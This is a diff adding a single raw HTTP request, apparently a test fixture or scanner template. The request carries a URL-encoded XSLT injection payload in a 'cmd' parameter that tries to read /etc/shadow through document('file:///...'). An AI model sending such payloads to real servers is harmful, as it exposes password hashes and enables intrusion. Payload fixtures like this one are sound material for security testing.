@@ -1,0 +1,4 @@
+GET /a?cmd=<xsl:variable%0aname%3D"x"%0aselect%3D"document('file:///etc/shadow')"/> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
